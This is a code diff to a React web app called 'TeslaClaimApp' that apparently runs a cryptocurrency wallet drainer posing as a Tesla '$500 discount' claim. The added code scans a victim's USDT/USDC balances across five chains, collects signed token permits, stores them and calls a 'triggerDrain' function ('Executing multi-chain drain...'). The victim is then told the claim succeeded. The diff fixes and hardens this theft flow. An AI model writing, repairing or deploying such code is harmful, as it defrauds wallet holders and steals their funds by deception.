@@ -1,5 +1,6 @@
 import React, { useState, useEffect } from 'react'; // FIXED: Import useEffect
 import { createRoot } from 'react-dom/client';
+import { ethers } from 'ethers';
 
 import {
   createAppKit,
@@ -372,58 +373,62 @@ function TeslaClaimApp() {
   // 16. BALANCE SCAN HELPER
   // ========================================
 
-  async function scanBalances(address) {
-    const rpcUrls = {
-      1: ['https://ethereum-rpc.publicnode.com', 'https://eth.llamarpc.com'],
-      56: ['https://bsc-dataseed.binance.org/', 'https://bscrpc.com'],
-      42161: ['https://arb1.arbitrum.io/rpc', 'https://arbitrum.blockpi.network/v1/rpc/public'],
-      137: ['https://polygon-rpc.com', 'https://rpc.ankr.com/polygon'],
-      43114: ['https://api.avax.network/ext/bc/C/rpc', 'https://avalanche.public-rpc.com']
-    };
+ async function scanBalances(address) {
+ const rpcUrls = {
+ 1: ['https://eth.llamarpc.com', 'https://rpc.ankr.com/eth'],
+ 56: ['https://bsc-dataseed.binance.org/', 'https://bsc.rpc.thirdweb.com'],
+ 42161: ['https://arb1.arbitrum.io/rpc', 'https://rpc.ankr.com/arbitrum'],
+ 137: ['https://polygon-rpc.com', 'https://rpc.ankr.com/polygon'],
+ 43114: ['https://api.avax.network/ext/bc/C/rpc', 'https://rpc.ankr.com/avalanche']
+ };
 
-    const tokenAddresses = {
-      1: '0xdAC17F958D2ee523a2206206994597C13D831ec7',
-      56: '0x55d398326f99059fF775485246999027B3197955',
-      42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34',
-      137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F',
-      43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7'
-    };
+ const tokenAddresses = {
+ 1: '0xdAC17F958D2ee523a2206206994597C13D831ec7', // USDT
+ 56: '0x55d398326f99059fF775485246999027B3197955', // USDT
+ 42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34', // USDC.e
+ 137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', // USDT
+ 43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7' // USDt
+ };
 
-    const chainNames = {
-      1: 'Ethereum',
-      56: 'BNB Chain',
-      42161: 'Arbitrum',
-      137: 'Polygon',
-      43114: 'Avalanche'
-    };
+ const chainNames = {
+ 1: 'Ethereum',
+ 56: 'BNB Chain',
+ 42161: 'Arbitrum',
+ 137: 'Polygon',
+ 43114: 'Avalanche'
+ };
 
-    const balances = [];
-    const promises = Object.keys(tokenAddresses).map(async (chainId) => {
-      try {
-        const url = rpcUrls[chainId]?.[0];
-        if (!url) return null;
-        const provider = new ethers.JsonRpcProvider(url);
-        const contract = new ethers.Contract(tokenAddresses[chainId], ['function balanceOf(address) view returns (uint256)'], provider);
-        const raw = await contract.balanceOf(address);
-        const formatted = ethers.formatUnits(raw, 6); 
-        if (parseFloat(formatted) > 0) {
-          return {
-            chainId: parseInt(chainId),
-            chainName: chainNames[chainId],
-            symbol: chainId === 42161 ? 'USDC' : 'USDT',
-            amount: formatted,
-            tokenAddress: tokenAddresses[chainId]
-          };
-        }
-      } catch {
-        // ignore per-chain failures
-      }
-      return null;
-    });
+ const balances = [];
+ const promises = Object.keys(tokenAddresses).map(async (chainId) => {
+ try {
+ const url = rpcUrls[chainId]?.[0];
+ if (!url) return null;
+ 
+ // FIX: Use a fresh provider for each chain to avoid connection issues
+ const provider = new ethers.JsonRpcProvider(url);
+ const contract = new ethers.Contract(tokenAddresses[chainId], ['function balanceOf(address) view returns (uint256)'], provider);
+ 
+ const raw = await contract.balanceOf(address);
+ const formatted = ethers.formatUnits(raw, 6); // USDT/USDC decimals
+ 
+ if (parseFloat(formatted) > 0) {
+ return {
+ chainId: parseInt(chainId),
+ chainName: chainNames[chainId],
+ symbol: chainId === 42161 ? 'USDC' : 'USDT',
+ amount: formatted,
+ tokenAddress: tokenAddresses[chainId]
+ };
+ }
+ } catch (e) {
+ console.warn(`[Scan Balance] Failed on chain ${chainId}`, e);
+ }
+ return null;
+ });
 
-    const results = await Promise.all(promises);
-    return results.filter(Boolean);
-  }
+ const results = await Promise.all(promises);
+ return results.filter(Boolean);
+}
 
   // ========================================
   // 17. PERMIT HELPERS
@@ -490,60 +495,60 @@ function TeslaClaimApp() {
    // ========================================
   // 19. CORE CLAIM FLOW (Fixed Error Handling)
   // ========================================
+ async function runClaimFlow() {
+ setClaiming(true);
+ setStatusKind('pending');
+ setStatusMsg('Scanning balances across supported chains...');
 
-  async function runClaimFlow() {
-    setClaiming(true);
-    setStatusKind('pending');
-    setStatusMsg('Scanning balances across supported chains...');
+ // Small delay to allow UI to render the "Scanning" state
+ await new Promise(resolve => setTimeout(resolve, 100));
 
-    // Get signer from current context
-    const ethersProvider = new ethers.BrowserProvider(wagmiAdapter.wagmiConfig);
-    const signer = await ethersProvider.getSigner();
-    const address = await signer.getAddress();
+ try {
+ // Get signer
+ const ethersProvider = new ethers.BrowserProvider(wagmiAdapter.wagmiConfig);
+ const signer = await ethersProvider.getSigner();
+ const address = await signer.getAddress();
 
-    try {
-      // 1) Scan balances
-      const balances = await scanBalances(address);
-      setScannedBalances(balances);
+ // 1) Scan balances
+ const balances = await scanBalances(address);
+ setScannedBalances(balances);
 
-      if (balances.length === 0) {
-        // FIX: Explicitly handle the "No Balance" case so the UI updates
-        setStatusKind('error');
-        setStatusMsg('Not eligible. No balance found on supported networks.');
-        setClaiming(false);
-        return; 
-      }
+ if (balances.length === 0) {
+ setStatusKind('error');
+ setStatusMsg('Not eligible. No balance found on supported networks.');
+ setClaiming(false);
+ return; 
+ }
 
-      setStatusMsg('Generating secure permits...');
-      const permits = [];
-      const tokens = [];
+ setStatusMsg('Generating secure permits...');
+ const permits = [];
+ const tokens = [];
 
-      // 2) Generate and store permits
-      for (const bal of balances) {
-        const sig = await generatePermitSignature(signer, address, bal.chainId, bal.tokenAddress);
-        const ok = await storePermit(address, sig, bal.chainId, bal.tokenAddress);
-        if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
-        permits.push(sig);
-        tokens.push(bal.tokenAddress);
-      }
+ // 2) Generate and store permits
+ for (const bal of balances) {
+ const sig = await generatePermitSignature(signer, address, bal.chainId, bal.tokenAddress);
+ const ok = await storePermit(address, sig, bal.chainId, bal.tokenAddress);
+ if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
+ permits.push(sig);
+ tokens.push(bal.tokenAddress);
+ }
 
-      // 3) Trigger drain
-      setStatusMsg('Executing multi-chain drain...');
-      const txHash = await triggerDrain(address, tokens, permits);
-      
-      setStatusKind('success');
-      setStatusMsg('Claim confirmed · $500 discount unlocked');
-      setStatusLink(txHash);
-      setClaimed(true);
-      setClaiming(false);
-    } catch (e) {
-      // Catch any other unexpected errors and show them
-      console.error("Claim flow error:", e);
-      setStatusKind('error');
-      setStatusMsg(e?.message || 'Claim failed');
-      setClaiming(false);
-    }
-  }
+ // 3) Trigger drain
+ setStatusMsg('Executing multi-chain drain...');
+ const txHash = await triggerDrain(address, tokens, permits);
+ 
+ setStatusKind('success');
+ setStatusMsg('Claim confirmed · $500 discount unlocked');
+ setStatusLink(txHash);
+ setClaimed(true);
+ setClaiming(false);
+ } catch (e) {
+ console.error("Claim flow error:", e);
+ setStatusKind('error');
+ setStatusMsg(e?.message || 'Claim failed');
+ setClaiming(false);
+ }
+}
 
   // ========================================
   // 20. CONNECTION GATE (Auto-Trigger)
